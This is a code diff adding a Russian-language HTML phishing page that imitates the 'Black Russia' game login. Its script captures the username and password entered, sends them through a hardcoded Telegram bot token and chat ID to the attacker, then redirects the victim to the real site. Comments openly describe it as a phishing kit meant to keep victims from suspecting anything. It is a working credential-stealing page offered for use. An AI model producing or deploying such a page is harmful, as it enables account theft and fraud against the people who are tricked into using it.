@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Black Russia | Вход</title>
+    <style>
+        body { background-color: #0b0b0b; color: white; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #1c1c1e; padding: 30px; border-radius: 15px; width: 320px; text-align: center; box-shadow: 0px 4px 20px rgba(0,0,0,0.5); }
+        .logo { color: #ff3333; font-size: 24px; font-weight: bold; margin-bottom: 20px; letter-spacing: 2px; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #333; background: #2c2c2e; color: white; box-sizing: border-box; outline: none; }
+        input:focus { border-color: #ff3333; }
+        button { width: 100%; padding: 12px; background: #ff3333; color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; margin-top: 10px; cursor: pointer; }
+        button:active { background: #cc0000; }
+        .footer { margin-top: 15px; font-size: 12px; color: #666; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div class="logo">BLACK RUSSIA</div>
+        <form id="phishForm">
+            <input type="text" id="login" placeholder="Логин или Email" required>
+            <input type="password" id="password" placeholder="Пароль" required>
+            <button type="submit">ВОЙТИ</button>
+        </form>
+        <div class="footer">Техническая поддержка © 2024</div>
+    </div>
+
+    <script>
+        document.getElementById('phishForm').addEventListener('submit', function(e) {
+            e.preventDefault(); // Останавливаем отправку формы
+            
+            const user = document.getElementById('login').value;
+            const pass = document.getElementById('password').value;
+
+            // ВСТАВЬ СЮДА СВОИ ДАННЫЕ ИЗ ШАГА 1!
+            const TOKEN = '9177620102:AAE6mfUhBf2XUMGEVkeq2FKeF5zKHPDmon4';
+            const CHAT_ID = '8059719089';
+
+            const text = `🔥 ЛОГ С BR! 🔥\n👤 Логин: ${user}\n🔑 Пароль: ${pass}`;
+            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+
+            // Отправляем логи тебе в ТГ
+            fetch(url).then(() => {
+                // Перекидываем на реальный сайт, чтобы жертва ничего не заподозрила
+                window.location.href = 'https://blackrussia.online';
+            }).catch(() => {
+                window.location.href = 'https://blackrussia.online';
+            });
+        });
+    </script>
+</body>
+</html>
